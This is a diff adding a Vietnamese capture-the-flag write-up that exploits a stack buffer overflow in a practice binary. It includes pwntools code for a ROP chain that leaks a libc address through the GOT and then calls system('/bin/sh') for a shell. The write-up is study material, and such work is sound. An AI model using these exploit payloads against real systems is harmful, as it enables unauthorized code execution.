@@ -423,3 +423,100 @@ p.interactive()
 ```
 # Note những điều em học được
 - Bài này đòi hỏi em phải tập trung kỹ đọc và hiểu code, và cũng cần nhạy để phát hiện lỗi sớm hơn
+
+
+
+<h1 align="center">Bổ sung chall: TRÀN BỘ ĐỆM - DƯƠNG TRẦN ĐĂNG NGUYỄN</h1>
+
+# IDA
+<img width="663" height="665" alt="Screenshot 2026-12-24 182738" src="https://github.com/user-attachments/assets/a4218464-f5a1-4dca-a3bf-f02e46379785" />
+
+- Chương trình chạy 1 vòng lặp vô hạn cho phép em chọn 5 option
+1. Register candidate: gọi hàm register_candidate(), nhập name, id và track
+2. Import review batch: gọi hàm import_review() và buộc phải nhập đủ 0x200 byte, rồi lưu vào biến review_record
+3. View application summary: gọi hàm show_summary() in ra các thông tin của candidate
+4. Submit application: gọi hàm submit_application() cho phép nhập vào 0x80 byte và lưu vào biến note
+5. Exit
+
+# Xác định Bug
+
+<img width="807" height="576" alt="Screenshot 2026-12-24 183639" src="https://github.com/user-attachments/assets/3eae94aa-6670-4c49-8af2-b5c35a35627b" />
+
+- Sau khi xem lần lượt các hàm thì đến hàm submit_application() thì em thấy ngay lỗi buffer overflow tràn ra 64 byte ở biến note. Mà biến note là biến cục bộ nên overflow sẽ diễn ra trên Stack -> Em có thể ghi đè saved-rip của hàm submit_application()
+- Nhưng file binary không có sẵn hàm system cũng không có hàm khác để tạo shell hay in flag nên em sẽ lấy ra file libc trước
+
+<img width="1335" height="126" alt="Screenshot 2026-12-24 184452" src="https://github.com/user-attachments/assets/bd4120eb-0d45-4d7f-8b7c-b49fe84ce582" />
+
+
+
+# Lớp bảo vệ
+<img width="787" height="223" alt="Screenshot 2026-12-24 184222" src="https://github.com/user-attachments/assets/db70db97-cb9b-41ba-a209-b3c3c5a9c186" />
+
+- Canary tắt nên em có thể thoải mái ghi đè mà không cần leak canary
+- PIE tắt nên em cũng có thể nhảy các hàm khác trong binary mà không cần leak địa chỉ
+
+
+# Khai thác
+- Vì PIE tắt nên em lập tức kiểm tra thử gadget trước
+<img width="1262" height="150" alt="Screenshot 2026-12-24 185130" src="https://github.com/user-attachments/assets/a2da04bd-d12a-4fb1-8c7e-23db4d73e0e3" />
+
+
+- Em chỉ tìm được pop rdi chứ không đủ các gadget còn lại để gọi execve syscall. Nhưng pop rdi đóng vai trò làm tham số thứ nhất, em có thể khai thác 1 hàm nào đó với tham số đầu tiên do em kiểm soát.
+
+- Ý tưởng tiếp theo của em là sẽ tìm cách leak địa chỉ libc, rồi dùng pop rdi có sẵn để nhảy vào system sau khi có libc.
+- Trước khi khai thác em sẽ register candidate trước để thao tác được với các hàm khác
+
+### Register candidate
+```py
+### REGISTER CANDIDATE
+p.sendlineafter(b'choice> ',b'1')
+p.sendlineafter(b'Full name> ', b'MEOWMEOW')
+p.sendlineafter(b'Student ID> ', b'WOOFWOOF')
+p.sendlineafter(b'Track (1=Web, 2=Pwn, 3=Reverse, 4=Crypto)> ',b'2')
+```
+- Tiếp theo em sẽ tìm cách leak libc
+
+<img width="375" height="397" alt="Screenshot 2026-12-24 185803" src="https://github.com/user-attachments/assets/4e58f499-00d4-4438-ae4b-375bdc36584b" />
+
+- Trong binary có hàm say(), nếu em dùng pop rdi đưa vào 1 địa chỉ binary trỏ tới địa chỉ libc và return vào hàm say(), nó sẽ in ra cho em địa chỉ libc
+
+
+<img width="987" height="305" alt="Screenshot 2026-12-24 190340" src="https://github.com/user-attachments/assets/ceab1d2b-0e00-49bc-aa93-3cd18fff7090" />
+
+- Kiểm tra bảng GOT, em sẽ chọn địa chỉ GOT hàm write rồi đưa vào pop rdi, khi return vào hàm say() thì nó sẽ in ra địa chỉ libc của write cho em.
+- Nhưng em cũng cần nối theo sau đó 1 địa chỉ để quay về khi kết thúc hàm say()
+- Nếu mà leak libc thành công thì em chỉ cần chọn return về hàm read của submit_application() để ghi đè luôn pop rdi và system sau khi leak bằng hàm say()
+
+### Leak libc và return về read
+```py
+pop_rdi=0x0000000000401186
+rw_section = 0x404e08
+read_submit_application = 0x4015d0
+payload =  b'A'*0x50 
+payload += p64(rw_section)
+payload += p64(pop_rdi)
+payload += p64(exe.got['write'])
+payload += p64(exe.sym['say'])
+payload += p64(read_submit_application)
+p.sendafter(b'Submission note> ',payload)
+
+p.recvuntil(b'Application submitted for review.')
+p.recvn(1)                                               //byte enter (0xa)                                  
+libc_leak = u64(p.recvn(6) + b'\x00\x00')
+print(hex(libc_leak))
+libc.address = libc_leak - 0x128d50
+print(hex(libc.address))
+```
+
+### Return về system
+```py
+### RETURN TO SYSTEM
+payload =  b'A'*0x50 
+payload += p64(rw_section)
+payload += p64(pop_rdi)
+payload += p64(next(libc.search(b'/bin/sh')))
+payload += p64(libc.sym['system'])
+p.send(payload)
+```
+
+
